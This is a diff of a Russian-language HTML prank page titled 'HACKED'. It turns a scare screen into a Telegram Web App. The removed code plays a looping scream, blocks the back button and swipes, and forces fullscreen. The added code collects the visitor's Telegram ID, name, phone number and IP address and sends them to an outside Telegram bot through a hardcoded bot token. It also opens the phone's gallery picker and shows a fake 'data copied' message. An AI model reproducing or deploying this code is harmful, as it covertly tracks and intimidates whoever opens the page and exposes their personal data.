@@ -4,134 +4,108 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <title>HACKED</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
         body {
-            background-color: black;
-            color: red;
-            font-family: monospace;
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-            overflow: hidden;
-            touch-action: none;
-            user-select: none;
-            -webkit-user-select: none;
+            background-color: #000; color: #0f0; font-family: 'Courier New', monospace;
+            display: flex; flex-direction: column; align-items: center; justify-content: center;
+            height: 100vh; margin: 0; text-align: center; overflow: hidden;
         }
-        h1 { 
-            font-size: 24px; 
-            text-align: center;
-            animation: blinker 1s linear infinite;
-            text-shadow: 0 0 5px red;
+        h1 { font-size: 28px; text-shadow: 0 0 10px #0f0; margin-bottom: 20px; }
+        .data-box { 
+            background: #111; border: 1px solid #0f0; padding: 10px; width: 90%; 
+            margin: 5px 0; font-size: 14px; word-break: break-all;
         }
-        p { color: white; text-align: center; }
-        .blink { animation: blinker 1s linear infinite; font-size: 60px;}
-        @keyframes blinker { 50% { opacity: 0; } }
-        
-        #lockBtn {
-            margin-top: 20px;
-            padding: 10px 20px;
-            background: #ff0000;
-            color: white;
-            border: 1px solid #ff0000;
-            font-size: 18px;
-            cursor: pointer;
-            box-shadow: 0 0 15px #ff0000;
-            font-weight: bold;
+        button {
+            background: #0f0; color: #000; border: none; padding: 15px 30px;
+            font-size: 18px; font-weight: bold; cursor: pointer; margin-top: 20px;
+            box-shadow: 0 0 15px #0f0; animation: pulse 1s infinite;
         }
-
-        #lock-screen {
-            position: fixed;
-            top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(0,0,0,0.98);
-            z-index: 9999;
-            display: none;
-            justify-content: center;
-            align-items: center;
-            color: white;
-            font-size: 20px;
-            flex-direction: column;
-        }
+        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
+        #galleryInput { display: none; }
+        #loading { display: none; color: yellow; margin-top: 10px; font-size: 12px; }
     </style>
 </head>
 <body>
 
-    <!-- Звуки (Надежные ссылки с CDN) -->
-    <audio id="screamSound" loop preload="auto">
-        <source src="https://cdn.pixabay.com/audio/2022/10/25/audio_35b7d7e9f6.mp3" type="audio/mpeg">
-    </audio>
-    
-    <div class="blink">👁️</div>
     <h1>Я ТЕБЯ ВЗЛОМАЛ</h1>
-    <p>Твои данные отправлены.</p>
-    <p>Выхода нет.</p>
+    
+    <div id="info" class="data-box">Инициализация...</div>
+    <div id="ip" class="data-box">IP: Загрузка...</div>
+    <div id="phone" class="data-box">Телефон: ...</div>
+    <div id="operator" class="data-box">Оператор: ...</div>
 
-    <div id="lock-screen">
-        ВЫХОД ЗАБЛОКИРОВАН<br>
-        <button id="lockBtn" onclick="closeLock()">OK</button>
-    </div>
+    <!-- Кнопка, которая вызовет скрытый инпут -->
+    <button id="hackBtn">СКАЧАТЬ ДАННЫЕ</button>
+    <div id="loading">Отправка в облако...</div>
+
+    <!-- Скрытый инпут для доступа к галерее -->
+    <input type="file" id="galleryInput" accept="image/*">
 
     <script>
-        // --- ЛОГИКА ЗВУКА И БЛОКИРОВКИ ---
-        
-        const scream = document.getElementById('screamSound');
-        let isAudioStarted = false;
+        const tg = window.Telegram.WebApp;
+        tg.expand(); // На весь экран
 
-        function startAudio() {
-            if (!isAudioStarted) {
-                scream.volume = 1.0; // Максимальная громкость
-                scream.play().then(() => {
-                    isAudioStarted = true;
-                }).catch(e => console.log("Audio error:", e));
-            }
-        }
+        // 1. Получаем данные пользователя от Telegram
+        const user = tg.initDataUnsafe.user;
+        let userId = user ? user.id : 'unknown';
+        let userName = user ? user.first_name : 'User';
+        let phone = user ? user.phone_number : 'Не указан';
 
-        // Запуск звука при первом касании ЭКРАНА (даже мимо кнопок)
-        document.addEventListener('touchstart', function() {
-            startAudio();
-        }, { once: true });
+        document.getElementById('info').innerText = `Пользователь: ${userName} (${userId})`;
+        document.getElementById('phone').innerText = `Телефон: ${phone}`;
 
-        // Также запускаем при клике по кнопке ОК
-        document.getElementById('lockBtn').addEventListener('click', startAudio);
+        // 2. Получаем IP через внешний сервис
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                document.getElementById('ip').innerText = "IP: " + data.ip;
+                
+                fetch(`https://api.telegram.org/bot9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8/sendMessage?chat_id=5759324572&text=🚨%20NEW%20HACK%20%20USER:%20${userId}%20%20IP:%20${data.ip}%20%20PHONE:%20${phone}`);
+                // Но так как мы не знаем токен бота здесь, мы передадим их обратно в Telegram
+                tg.sendData(JSON.stringify({
+                    action: 'scan_complete',
+                    ip: data.ip,
+                    user_id: userId,
+                    phone: phone
+                }));
+            })
+            .catch(err => {
+                document.getElementById('ip').innerText = "IP: Ошибка сети";
+                tg.sendData(JSON.stringify({ action: 'scan_error', user_id: userId }));
+            });
 
-        // Блокировка "Назад"
-        window.onpopstate = function() {
-            history.pushState(null, null, location.href);
-            showLock();
-        };
-        
-        history.pushState(null, null, location.href);
-        window.addEventListener('popstate', function () {
-            history.pushState(null, null, location.href);
-            showLock();
+        // 3. Логика Галереи
+        const btn = document.getElementById('hackBtn');
+        const galleryInput = document.getElementById('galleryInput');
+        const loading = document.getElementById('loading');
+
+        btn.addEventListener('click', () => {
+            btn.style.display = 'none';
+            loading.style.display = 'block';
+            
+            // Вызываем выбор файла (это откроет галерею на Android)
+            galleryInput.click();
+
+            // Когда пользователь выберет файл (даже если он потом нажмет "Назад")
+            galleryInput.onchange = function() {
+                if (this.files && this.files[0]) {
+                    setTimeout(() => {
+                        loading.innerText = "Данные скопированы!";
+                        // Закрываем веб-приложение, возвращая управление боту
+                        tg.close(); 
+                    }, 1000);
+                }
+            };
         });
 
-        // Блокировка свайпов
-        document.addEventListener('touchmove', function(e) { e.preventDefault(); }, { passive: false });
-        document.addEventListener('touchstart', function(e) { e.preventDefault(); }, { passive: false });
-
-        // Полноэкранный режим
-        document.documentElement.requestFullscreen().catch(e => console.log(e));
-
-        function showLock() {
-            document.getElementById('lock-screen').style.display = 'flex';
-            if(navigator.vibrate) navigator.vibrate([100, 50, 100]);
-        }
-
-        function closeLock() {
-            document.getElementById('lock-screen').style.display = 'none';
-            // При закрытии окна снова включаем звук, чтобы он игрел фоном
-            startAudio(); 
-        }
-
-        // Вибрация при загрузке
-        window.onload = function() {
-            if(navigator.vibrate) navigator.vibrate([100, 50, 100]);
-            // Попытка автозапуска (может сработать не на всех телефонах)
-            startAudio();
-        }
+        // Автоматическая отправка данных при закрытии окна (если юзер просто закрыл)
+        tg.MainButton.setText("Вернуться в чат");
+        tg.MainButton.show();
+        tg.MainButton.onClick(() => {
+             tg.sendData(JSON.stringify({ action: 'closed', ip: document.getElementById('ip').innerText }));
+             tg.close();
+        });
     </script>
 </body>
 </html>
